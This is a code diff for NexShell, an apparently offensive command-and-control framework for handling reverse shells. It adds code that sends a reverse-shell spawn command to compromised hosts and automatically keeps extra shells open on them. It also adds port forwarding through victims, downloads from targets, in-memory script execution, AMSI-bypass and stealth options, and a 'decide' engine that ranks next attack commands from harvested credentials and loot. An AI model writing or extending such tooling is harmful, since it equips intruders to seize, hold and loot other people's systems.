+        if not host:
+            logger.warning("No LHOST available for spawn")
+            return None
+        if port is None:
+            ports = getattr(options, 'ports', None) or [4444]
+            port = ports[0]
+        try:
+            port = int(port)
+        except (TypeError, ValueError):
+            logger.warning(f"Invalid spawn port: {port}")
+            return None
+        if not any(getattr(listener, 'port', None) == port
+                   for listener in core.listeners.values()):
+            TCPListener('any', port)
+        command = self._reverse_shell_command(host, port)
+        if not command:
+            logger.warning("Could not build spawn command")
+            return None
+        self.exec(command, timeout=8)
+        logger.info(f"Spawn sent to {self.ip}; awaiting {host}:{port}")
+        return host, port
+
+    def get_remote_completion(self, text):
+        token = (text or '').rsplit(' ', 1)[-1]
+        if not token:
+            return []
+        if self.OS == 'Windows':
+            quoted = self._quote_powershell(token)
+            command = (
+                f"powershell -NoP -NonI -Command \"Get-ChildItem -Name "
+                f"-Path {quoted}* -ErrorAction SilentlyContinue\""
+            )
+        else:
+            command = (
+                f'for f in {token}*; do [ -e "$f" ] && printf "%s\\n" "$f"; '
+                f'done'
+            )
+        try:
+            output = self.exec(command, timeout=5)
+        except Exception:
+            return []
+        return [line.strip() for line in output.splitlines() if line.strip()]
 
     def get_remote_completion(self, text):
         return []
@@ -1702,29 +2432,52 @@ class BetterCMD:
         # Build prompt_toolkit session once
         if self._pt_session is None:
             self._pt_session = self._build_pt_session()
-        while not self.stop:
+
+        try:
+            from prompt_toolkit.patch_stdout import patch_stdout
+            has_patch = True
+        except ImportError:
+            has_patch = False
+
+        class _NxDummyCtx:
+            def __enter__(self): return self
+            def __exit__(self, *a): pass
+
+        import sys as _sys
+        # patch_stdout on Windows uses Win32Output which replaces \x1b (ESC)
+        # with '?' — disable it so ANSI goes directly to the VT-enabled console
+        _use_patch = has_patch and _sys.stdout.isatty() and not IS_WINDOWS
+        if _use_patch:
             try:
-                self.active.wait()
-                if self.cmdqueue:
-                    line = self.cmdqueue.pop(0)
-                elif self._pt_session:
-                    # Bind completer to current menu so it knows the do_* commands
-                    if hasattr(self._pt_session, '_nexcompleter') and hasattr(self, '_menu_ref'):
-                        self._pt_session._nexcompleter.bind_menu(self._menu_ref)
-                    p_str = (self.prompt or "> ").replace('\001', '').replace('\002', '')
-                    line = self._pt_session.prompt(_PTANSI(p_str))
-                else:
-                    line = input(self.prompt)
-                line = self.precmd(line)
-                stop = self.onecmd(line)
-                stop = self.postcmd(stop, line)
-                if stop: self.active.clear()
-            except EOFError:
-                self.onecmd('EOF')
-            except KeyboardInterrupt:
-                print("^C"); self.interrupt()
-            except Exception as e:
-                logger.error(f"Menu error: {e}")
+                ctx = patch_stdout()
+            except Exception:
+                ctx = _NxDummyCtx()
+        else:
+            ctx = _NxDummyCtx()
+
+        with ctx:
+            while not self.stop:
+                try:
+                    self.active.wait()
+                    if self.cmdqueue:
+                        line = self.cmdqueue.pop(0)
+                    elif self._pt_session:
+                        if hasattr(self._pt_session, '_nexcompleter') and hasattr(self, '_menu_ref'):
+                            self._pt_session._nexcompleter.bind_menu(self._menu_ref)
+                        p_str = (self.prompt or '> ').replace('\001', '').replace('\002', '')
+                        line = self._pt_session.prompt(_PTANSI(p_str))
+                    else:
+                        line = input(self.prompt)
+                    line = self.precmd(line)
+                    stop = self.onecmd(line)
+                    stop = self.postcmd(stop, line)
+                    if stop: self.active.clear()
+                except EOFError:
+                    self.onecmd('EOF')
+                except KeyboardInterrupt:
+                    print("^C"); self.interrupt()
+                except Exception as e:
+                    logger.error(f"Menu error: {e}")
 
     def onecmd(self, line):
         cmd, arg, line = self.parseline(line)
@@ -1840,7 +2593,7 @@ class MainMenu(BetterCMD):
             "Workflows":          ['workflow'],
             "Reporting":          ['report'],
             "Configuration":      ['config', 'template'],
-            "Platform":           ['health', 'stats'],
+            "Platform":           ['health', 'stats', 'decide'],
             # ──────────────────────────────────────────────────────────────────
             "Miscellaneous":       ['help','history','lhost','share','whoami','cd','reset','clear|cls','SET','exit|quit|q'],
         }
@@ -1881,45 +2634,66 @@ class MainMenu(BetterCMD):
         if self._pt_session and hasattr(self._pt_session, '_nexcompleter'):
             self._pt_session._nexcompleter.bind_menu(self)
 
-        while not self.stop:
+        try:
+            from prompt_toolkit.patch_stdout import patch_stdout
+            has_patch = True
+        except ImportError:
+            has_patch = False
+
+        class _NxDummyCtx:
+            def __enter__(self): return self
+            def __exit__(self, *a): pass
+
+        import sys as _sys
+        _use_patch = has_patch and _sys.stdout.isatty() and not IS_WINDOWS
+        if _use_patch:
             try:
-                self.active.wait()
-                # ── Read line ────────────────────────────────────────────────
-                if self.cmdqueue:
-                    raw = self.cmdqueue.pop(0)
-                elif self._pt_session:
-                    p_str = (self.prompt or '> ').replace('\001', '').replace('\002', '')
-                    raw = self._pt_session.prompt(_PTANSI(p_str))
-                else:
-                    raw = input(self.prompt)
+                ctx = patch_stdout()
+            except Exception:
+                ctx = _NxDummyCtx()
+        else:
+            ctx = _NxDummyCtx()
 
-                # Ctrl+L → clear screen
-                if raw in ('\x0c', '\x0c\n') or raw.strip() == '\x0c':
-                    self.do_clear(None); continue
+        with ctx:
+            while not self.stop:
+                try:
+                    self.active.wait()
+                    # -- Read line
+                    if self.cmdqueue:
+                        raw = self.cmdqueue.pop(0)
+                    elif self._pt_session:
+                        p_str = (self.prompt or '> ').replace('\001', '').replace('\002', '')
+                        raw = self._pt_session.prompt(_PTANSI(p_str))
+                    else:
+                        raw = input(self.prompt)
 
-                # Empty → quick actions bar
-                if not raw.strip():
-                    ui = _load_ui()
-                    if ui and sys.stdout.isatty():
-                        ui.show_quick_actions(
-                            has_session = bool(self.sid),
-                            n_listeners = len(core.listeners),
-                        )
-                    continue
+                    # Ctrl+L -> clear screen
+                    if raw in ('\x0c', '\x0c\n') or raw.strip() == '\x0c':
+                        self.do_clear(None); continue
 
-                line = self.precmd(raw)
-                self._precmd_hook(line)
-                stop = self.onecmd(line)
-                self._postcmd_hook(line)
-                stop = self.postcmd(stop, line)
-                if stop:
-                    self.active.clear()
-            except EOFError:
-                self.onecmd('EOF')
-            except KeyboardInterrupt:
-                print("^C"); self.interrupt()
-            except Exception as e:
-                logger.error(f"Menu error: {e}")
+                    # Empty -> quick actions bar
+                    if not raw.strip():
+                        ui = _load_ui()
+                        if ui and sys.stdout.isatty():
+                            ui.show_quick_actions(
+                                has_session = bool(self.sid),
+                                n_listeners = len(core.listeners),
+                            )
+                        continue
+
+                    line = self.precmd(raw)
+                    self._precmd_hook(line)
+                    stop = self.onecmd(line)
+                    self._postcmd_hook(line)
+                    stop = self.postcmd(stop, line)
+                    if stop:
+                        self.active.clear()
+                except EOFError:
+                    self.onecmd('EOF')
+                except KeyboardInterrupt:
+                    print("^C"); self.interrupt()
+                except Exception as e:
+                    logger.error(f"Menu error: {e}")
 
     @property
     def active_sessions(self):
@@ -2092,25 +2866,70 @@ class MainMenu(BetterCMD):
         if line:
             self.do_interact(line); return
         if not core.sessions:
-            cmdlogger.warning("No sessions yet 🪲")
+            cmdlogger.warning("No sessions — start a listener and wait for connections")
             return
-        for host, sessions in tuple(core.hosts.items()):
-            if not sessions: continue
-            print(f'\n  ➤  {sessions[0].name_colored}')
-            tbl = Table(joinchar=' │ ')
-            tbl.header = [paint(h).teal for h in ('ID','Shell','OS','User','Tag','Duration')]
-            for s in tuple(sessions):
-                ID = paint(f'[{s.id}]').red if self.sid==s.id else paint(f' {s.id}').yellow
-                dur = str(datetime.now() - s.connected_at).split('.')[0]
-                tbl += [
-                    ID,
-                    paint(s.type).lime if s.type=='PTY' else s.type,
-                    paint(s.OS).cyan,
-                    s.user or '?',
-                    s.tag or '-',
-                    dur,
-                ]
-            print(indent(str(tbl), '    '), '\n')
+        total = len(core.sessions)
+        # ── Rich table (preferred) ────────────────────────────────────────
+        if HAS_RICH:
+            from rich.table import Table as _RT
+            from rich.console import Console as _RC
+            from rich import box as _rbox
+            _rc = _RC(highlight=False)
+            t = _RT(
+                box=_rbox.SIMPLE_HEAD,
+                show_header=True,
+                header_style="bold cyan",
+                border_style="bright_black",
+                title=f"[bold purple]Sessions[/] [dim]({total} total)[/]",
+                title_justify="left",
+                expand=False,
+                padding=(0, 1),
+            )
+            t.add_column("ID",       style="bold yellow", width=4,  justify="center")
+            t.add_column("●",        width=3,             justify="center")
+            t.add_column("Host",     style="cyan",        min_width=16)
+            t.add_column("User",     style="green",       min_width=12)
+            t.add_column("OS",       style="white",       min_width=8)
+            t.add_column("Shell",    style="bright_blue", width=10)
+            t.add_column("Tag",      style="magenta",     min_width=6)
+            t.add_column("Duration", style="dim",         min_width=8)
+
+            for s in sorted(core.sessions.values(), key=lambda x: x.id):
+                active = self.sid == s.id
+                dot    = "[bold green]●[/]" if active else "[dim]○[/]"
+                sid    = f"[bold red][{s.id}][/]" if active else str(s.id)
+                shell  = f"[bold lime]{s.type}[/]" if s.type == "PTY" else s.type
+                host   = getattr(s, "ip", None) or getattr(s, "hostname", "?")
+                user   = s.user or "?"
+                os_    = s.OS or "?"
+                tag    = s.tag or "[dim]—[/]"
+                dur    = str(datetime.now() - s.connected_at).split(".")[0]
+                t.add_row(sid, dot, host, user, os_, shell, tag, dur)
+
+            print()
+            _rc.print(t)
+            if self.sid and self.sid in core.sessions:
+                s = core.sessions[self.sid]
+                if HAS_RICH:
+                    _rc.print(f"  [dim]Active:[/] [bright_yellow][[{self.sid}]][/] {s.user}@{getattr(s, 'ip', '?')}")
+                else:
+                    print(f"  Active: [{self.sid}] {s.user}@{getattr(s,'ip','?')}")
+            print()
+        else:
+            # ── Fallback plain table ──────────────────────────────────────
+            hdr = f"  {'ID':>4}  {'Status':^6}  {'Host':<18}  {'User':<14}  {'OS':<10}  {'Shell':<8}  {'Tag':<10}  Duration"
+            sep = "  " + "─" * (len(hdr) - 2)
+            print()
+            print(paint(hdr).teal)
+            print(sep)
+            for s in sorted(core.sessions.values(), key=lambda x: x.id):
+                active = self.sid == s.id
+                dot    = paint("●").lime if active else paint("○").darkgrey
+                sid    = paint(f"[{s.id}]").red if active else paint(f" {s.id} ").yellow
+                host   = getattr(s, "ip", None) or "?"
+                dur    = str(datetime.now() - s.connected_at).split(".")[0]
+                print(f"  {str(sid):>4}  {str(dot):^6}  {host:<18}  {s.user or '?':<14}  {s.OS or '?':<10}  {s.type:<8}  {s.tag or '-':<10}  {dur}")
+            print()
 
     def do_use(self, ID):
         """[SessionID|none] — Select a session"""
@@ -2190,45 +3009,158 @@ class MainMenu(BetterCMD):
     def do_spawn(self, line):
         """[Port] [Host] — Spawn a new session"""
         if not self._require_session(): return
-        core.sessions[self.sid].spawn()
+        parts = (line or '').split()
+        port = parts[0] if parts else None
+        host = parts[1] if len(parts) > 1 else None
+        result = core.sessions[self.sid].spawn(port=port, host=host)
+        if not result:
+            cmdlogger.warning("Spawn did not start")
 
     def do_maintain(self, line):
-        """[N] — Maintain N active shells per host"""
+        """[N] - Maintain N active shells per host"""
         if line and line.isnumeric():
             options.maintain = int(line)
             logger.info(f"Maintain set to {paint(options.maintain).yellow}")
+            if self.sid in core.sessions:
+                spawned = core.sessions[self.sid].maintain()
+                if spawned:
+                    logger.info(f"Spawned {spawned} maintenance shell(s)")
         else:
             st = paint('Enabled').lime if options.maintain>=2 else paint('Disabled').red
             logger.info(f"Maintain: {options.maintain}  {st}")
 
     def do_download(self, items):
-        """<glob> — Download files from target"""
+        """<glob> - Download files from target"""
         if not self._require_session(): return
-        if items: core.sessions[self.sid].download(items)
+        if items:
+            downloaded = core.sessions[self.sid].download(items)
+            for path in downloaded:
+                logger.info(f"Saved: {paint(path).lime}")
         else: cmdlogger.warning("Specify file(s)")
 
     def do_upload(self, items):
-        """<glob|URL> — Upload files to target"""
+        """<glob|URL> - Upload files to target"""
         if not self._require_session(): return
-        if items: core.sessions[self.sid].upload(items)
+        if items:
+            uploaded = core.sessions[self.sid].upload(items)
+            for path in uploaded:
+                logger.info(f"Remote: {paint(path).lime}")
         else: cmdlogger.warning("Specify file(s)")
 
     def do_open(self, items):
-        """<glob> — Download and open files locally"""
+        """<glob> - Download and open files locally"""
         if not self._require_session(): return
-        if items: core.sessions[self.sid].download(items)
+        if items:
+            downloaded = core.sessions[self.sid].download(items)
+            for path in downloaded:
+                logger.info(f"Saved: {paint(path).lime}")
+                if IS_WINDOWS:
+                    try: os.startfile(path)
+                    except OSError as exc: logger.warning(str(exc))
+                else:
+                    opener = 'open' if platform.system() == 'Darwin' else 'xdg-open'
+                    try: subprocess.Popen([opener, path])
+                    except OSError as exc: logger.warning(str(exc))
         else: cmdlogger.warning("Specify file(s)")
 
     def do_script(self, item):
-        """<local|URL> — Run script in-memory on target"""
+        """<local|URL> - Run script in-memory on target"""
         if not self._require_session(): return
-        if item: core.sessions[self.sid].script(item)
+        if item:
+            output = core.sessions[self.sid].script(item)
+            if output: print(output)
         else: cmdlogger.warning("Specify script")
 
     def do_portfwd(self, line):
-        """<host:port -> host:port> — Port forwarding"""
+        """[list|stop] [bind:port -> host:port] - TCP port forwarding"""
+        line = (line or '').strip()
+        if not line or line == 'list':
+            rows = []
+            sessions = ([core.sessions[self.sid]] if self.sid in core.sessions
+                        else core.sessions.values())
+            for session in sessions:
+                for forward in session.forwards.values():
+                    info = forward.status()
+                    rows.append([
+                        str(session.id), info['bind'], info['remote'],
+                        info['relay'], str(info['active']),
+                    ])
+            if not rows:
+                print("  No active port forwards")
+                return
+            print()
+            for row in rows:
+                print("  " + "  ".join(row))
+            print()
+            return
+        if line.startswith('stop'):
+            if not self._require_session(): return
+            parts = line.split()
+            port = parts[1] if len(parts) > 1 else 'all'
+            stopped = core.sessions[self.sid].stop_portfwd(port)
+            logger.info(f"Stopped {stopped} port forward(s)")
+            return
         if not self._require_session(): return
-        cmdlogger.warning("Port forwarding: full impl in v1.1")
+
+        tokens = line.split()
+        if tokens and tokens[0] == 'add':
+            tokens = tokens[1:]
+        if '->' in tokens:
+            tokens.remove('->')
+
+        bind_host = '127.0.0.1'
+        bind_port = rhost = rport = relay_host = None
+        if tokens and tokens[0].startswith('-') and tokens[0] in (
+            '-l', '-b', '-r', '-p', '--relay-host'
+        ):
+            index = 0
+            while index < len(tokens):
+                flag = tokens[index]
+                value = tokens[index + 1] if index + 1 < len(tokens) else None
+                if value is None:
+                    cmdlogger.warning(f"Missing value for {flag}")
+                    return
+                if flag == '-l':
+                    bind_port = value
+                elif flag == '-b':
+                    bind_host = value
+                elif flag == '-r':
+                    rhost = value
+                elif flag == '-p':
+                    rport = value
+                elif flag == '--relay-host':
+                    relay_host = value
+                index += 2
+        elif len(tokens) == 2:
+            first, second = tokens
+            if ':' in first:
+                bind_host, bind_port = first.rsplit(':', 1)
+            else:
+                bind_port = first
+            if ':' not in second:
+                cmdlogger.warning("Remote endpoint must be host:port")
+                return
+            rhost, rport = second.rsplit(':', 1)
+        else:
+            cmdlogger.warning(
+                "Usage: portfwd [add] -l <lport> -r <rhost> -p <rport> "
+                "[-b 127.0.0.1] | portfwd <lport> <rhost:rport> | "
+                "portfwd list | portfwd stop <lport|all>"
+            )
+            return
+
+        if not str(bind_port).isdigit() or not str(rport).isdigit():
+            cmdlogger.warning("Ports must be numeric")
+            return
+        forward = core.sessions[self.sid].portfwd(
+            bind_host, int(bind_port), rhost, int(rport), relay_host
+        )
+        if forward:
+            info = forward.status()
+            print(
+                f"\n  Forward {paint(info['bind']).lime} -> "
+                f"{paint(info['remote']).lime}  relay={info['relay']}\n"
+            )
 
     def do_run(self, line):
         """[module] [args] — Run an operational module"""
@@ -4281,6 +5213,172 @@ class MainMenu(BetterCMD):
             cmdlogger.warning(f"Unknown config subcommand: {sub}")
 
     # ── health ────────────────────────────────────────────────────────────────
+    def _build_decision_context(self):
+        """Collect live operation state for the decision engine."""
+        sessions = []
+        for session in core.sessions.values():
+            sessions.append({
+                'id': getattr(session, 'id', 0),
+                'host': getattr(session, 'ip', ''),
+                'os': getattr(session, 'OS', 'Unknown'),
+                'user': getattr(session, 'user', ''),
+                'is_root': getattr(session, 'is_root', False),
+                'shell_type': getattr(session, 'type', 'unknown'),
+                'tag': getattr(session, 'tag', ''),
+            })
+
+        hosts = []
+        findings = []
+        services = []
+        credentials = []
+        loot = []
+        objectives = []
+        available_plugins = None
+
+        inventory = _try_import('inventory', 'inventory')
+        if inventory:
+            try:
+                hosts = [host.to_dict() for host in inventory.all()]
+            except Exception:
+                hosts = []
+
+        findings_mgr = _try_import('inventory', 'findings')
+        if findings_mgr:
+            try:
+                findings = [finding.to_dict()
+                            for finding in findings_mgr.list_by_severity()]
+            except Exception:
+                findings = []
+
+        service_inventory = _try_import('inventory.services', 'services')
+        if service_inventory:
+            try:
+                services = [service.to_dict()
+                            for service in service_inventory.all()]
+            except Exception:
+                services = []
+
+        cred_store = _try_import('inventory.credentials', 'cred_store')
+        if cred_store:
+            try:
+                credentials = [cred.to_dict() for cred in cred_store.all()]
+            except Exception:
+                credentials = []
+
+        db = _try_import('db', 'get_db')
+        if db:
+            try:
+                db = db()
+                loot = db.search_loot()[:2000]
+                if not sessions:
+                    sessions = db.list_sessions(status='active')
+                operations = db.list_operations()
+                active = next(
+                    (operation for operation in operations
+                     if operation.get('status') == 'active'),
+                    operations[0] if operations else {},
+                )
+                objectives = active.get('objectives', [])
+            except Exception:
+                pass
+
+        registry = _try_import('core.plugin', 'registry')
+        if registry is not None:
+            try:
+                available_plugins = sorted(registry._plugins.keys())
+            except Exception:
+                available_plugins = None
+
+        return {
+            'sessions': sessions,
+            'hosts': hosts,
+            'services': services,
+            'findings': findings,
+            'credentials': credentials,
+            'loot': loot,
+            'objectives': objectives,
+            'available_plugins': available_plugins,
+        }
+
+    def do_decide(self, line):
+        """[N] [--goal G] [--risk low|medium|high|critical] - Rank next actions"""
+        DecisionEngine = _try_import('core.decision', 'DecisionEngine')
+        if not DecisionEngine:
+            cmdlogger.error("Decision engine not available")
+            return
+
+        args = (line or '').split()
+        limit = 5
+        goal = None
+        max_risk = None
+        index = 0
+        while index < len(args):
+            token = args[index]
+            if token.isdigit():
+                limit = max(1, min(50, int(token)))
+            elif token in ('--goal', '-g') and index + 1 < len(args):
+                goal = args[index + 1].lower()
+                index += 1
+            elif token.startswith('--goal='):
+                goal = token.split('=', 1)[1].lower()
+            elif token in ('--risk', '-r') and index + 1 < len(args):
+                max_risk = args[index + 1].lower()
+                index += 1
+            elif token.startswith('--risk='):
+                max_risk = token.split('=', 1)[1].lower()
+            else:
+                cmdlogger.warning(f"Unknown decide option: {token}")
+                return
+            index += 1
+
+        try:
+            report = DecisionEngine().evaluate(
+                self._build_decision_context(),
+                limit=limit,
+                goal=goal,
+                max_risk=max_risk,
+            )
+        except ValueError as exc:
+            cmdlogger.error(str(exc))
+            return
+
+        print()
+        filters = []
+        if goal:
+            filters.append(f"goal={goal}")
+        if max_risk:
+            filters.append(f"max_risk={max_risk}")
+        suffix = f" ({', '.join(filters)})" if filters else ""
+        print(f"  Decision Engine - top {limit}{suffix}")
+        print("  " + "-" * 76)
+        if not report.decisions:
+            print("  No actionable decision from the current state.")
+            print("  Add a session, service, credential, or finding and retry.")
+            print()
+            return
+
+        for decision in report.decisions:
+            risk_color = {
+                'low': paint(decision.action.risk).lime,
+                'medium': paint(decision.action.risk).yellow,
+                'high': paint(decision.action.risk).orange,
+                'critical': paint(decision.action.risk).red,
+            }.get(decision.action.risk, decision.action.risk)
+            target = decision.action.target or 'global'
+            print(f"  {decision.rank}. {decision.action.title}  "
+                  f"[{paint(f'{decision.score:.1f}').cyan}]")
+            print(f"     target={target}  risk={risk_color}  "
+                  f"confidence={decision.action.confidence:.0%}  "
+                  f"effort={decision.action.effort}/10")
+            print(f"     run: {paint(decision.action.command).lime}")
+            if decision.reasons:
+                print(f"     why: {decision.reasons[0]}")
+            print()
+        if report.suppressed:
+            print(f"  {report.suppressed} lower-ranked or filtered action(s) "
+                  f"suppressed.")
+            print()
+
     def do_health(self, line):
         """— Platform health monitor (CPU/RAM/sessions/DB/plugins)"""
         h = _try_import('services.health', 'health')
@@ -4290,15 +5388,44 @@ class MainMenu(BetterCMD):
 
     # ── stats ─────────────────────────────────────────────────────────────────
     def do_stats(self, line):
-        """— Engagement analytics (session duration, OS dist., loot breakdown)"""
-        a = _try_import('services.health', 'analytics')
-        if not a:
-            cmdlogger.error("Analytics module not loaded"); return
-        print(a.format_report())
+        """— Show C2 server statistics"""
+        total    = len(core.sessions)
+        pty_cnt  = sum(1 for s in core.sessions.values() if s.type == "PTY")
+        basic_cnt = total - pty_cnt
+        hosts_cnt = len(set(getattr(s,"ip","?") for s in core.sessions.values()))
+        listeners = len(getattr(core, "listeners", []))
+        up_since  = getattr(core, "start_time", None)
+        uptime    = str(datetime.now() - up_since).split(".")[0] if up_since else "?"
+        lhost     = options.lhost
 
-    # ══════════════════════════════════════════════════════════════════════════
-    # EXIT
-    # ══════════════════════════════════════════════════════════════════════════
+        if HAS_RICH:
+            from rich.table import Table as _RT
+            from rich.console import Console as _RC
+            from rich import box as _rbox
+            _rc = _RC(highlight=False)
+            t = _RT(box=_rbox.SIMPLE, show_header=False, expand=False, padding=(0,2))
+            t.add_column("Key",   style="dim cyan",  width=20)
+            t.add_column("Value", style="bold white")
+            t.add_row("LHOST",       lhost)
+            t.add_row("Uptime",      uptime)
+            t.add_row("Sessions",    f"[bold]{total}[/] ([green]{pty_cnt} PTY[/], [yellow]{basic_cnt} basic[/])")
+            t.add_row("Listeners",   str(listeners))
+            t.add_row("Unique Hosts",str(hosts_cnt))
+            t.add_row("Ports",       ", ".join(str(p) for p in options.ports))
+            t.add_row("Stealth Mode","[bold red]ON[/]" if options.stealth_mode else "[dim]off[/]")
+            t.add_row("Auto-TTY",    "[green]yes[/]" if options.auto_tty else "[dim]no[/]")
+            print()
+            _rc.print(t)
+            print()
+        else:
+            print()
+            print(f"  {paint('LHOST').teal}          {lhost}")
+            print(f"  {paint('Sessions').teal}       {total} ({pty_cnt} PTY, {basic_cnt} basic)")
+            print(f"  {paint('Listeners').teal}      {listeners}")
+            print(f"  {paint('Uptime').teal}         {uptime}")
+            print()
+
+
     def do_exit(self, line):
         """— Exit NexShell"""
         if ask(f"Exit NexShell?{self.active_sessions} (y/N): ").lower() == 'y':
@@ -4348,6 +5475,7 @@ def build_parser():
     nexshell --auto-share            Auto-start tools/ HTTP share server
     nexshell --lhost 10.10.14.1      Set LHOST explicitly at startup
     nexshell --no-auto-tty           Disable auto TTY upgrade on connection
+    nexshell --tui                   Launch the C2 operator terminal
         """)
     )
     p.add_argument('host', nargs='?', help='Connect to bind shell at this host')
@@ -4376,6 +5504,8 @@ def build_parser():
     p.add_argument('--windows',      action='store_true', help='Show Windows payloads only')
     p.add_argument('--linux',        action='store_true', help='Show Linux payloads only')
     p.add_argument('--amsi',         action='store_true', help='Show AMSI bypass snippets')
+    p.add_argument('--tui',          action='store_true',
+                   help='Launch the interactive C2 operator terminal')
     p.add_argument('--debug',        action='store_true', help='Enable debug logging')
     p.add_argument('-v','--version', action='version', version=f'%(prog)s {__version__}')
     return p
@@ -4384,6 +5514,26 @@ def build_parser():
 # ══════════════════════════════════════════════════════════════════════════════
 #  WINDOWS UTF-8 STDOUT FIX
 # ══════════════════════════════════════════════════════════════════════════════
+
+
+def _parse_ports(spec: str) -> list:
+    """Parse a comma-separated port list, failing with a clear message."""
+    ports = []
+    for chunk in str(spec or '').split(','):
+        chunk = chunk.strip()
+        if not chunk:
+            continue
+        try:
+            port = int(chunk)
+        except ValueError:
+            raise SystemExit(f"[!] Invalid port '{chunk}' in --port {spec!r}")
+        if not 1 <= port <= 65535:
+            raise SystemExit(f"[!] Port out of range: {port}")
+        if port not in ports:
+            ports.append(port)
+    if not ports:
+        raise SystemExit("[!] No port given; use -p <port>")
+    return ports
 
 
 # ══════════════════════════════════════════════════════════════════════════════
@@ -4538,6 +5688,19 @@ def main():
     global menu
 
     args = build_parser().parse_args()
+
+    if args.tui:
+        try:
+            from c2.tui import NexShellTUI
+        except ImportError as exc:
+            print(
+                f"[!] TUI dependencies unavailable: {exc}\n"
+                "    Install with: pip install -r requirements_c2.txt",
+                file=sys.stderr,
+            )
+            sys.exit(2)
+        NexShellTUI().run()
+        return
 
     # Apply options
     options.no_upgrade      = args.no_upgrade
